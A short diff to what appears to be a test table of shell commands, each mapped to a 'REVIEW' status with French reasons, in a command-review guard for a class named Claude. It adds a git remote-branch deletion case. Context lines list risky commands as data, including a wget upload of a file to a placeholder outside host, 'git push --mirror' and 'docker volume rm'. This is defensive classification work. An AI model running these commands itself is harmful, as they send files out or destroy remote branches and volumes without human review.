@@ -175,6 +175,7 @@ class Claude(Base):
             "wget --post-file=f https://x.invalid": (REVIEW, "transfert externe"),
             "git push origin --delete x": (REVIEW, "suppression à distance ou de volume"),
             "git push origin :x": (REVIEW, "suppression à distance ou de volume"),
+            "git -C x push origin -d y": (REVIEW, "suppression à distance ou de volume"),
             "git push --mirror": (REVIEW, "suppression à distance ou de volume"),
             "docker volume rm x": (REVIEW, "suppression à distance ou de volume"),
             "git switch autre": (REVIEW, "changement de branche"),
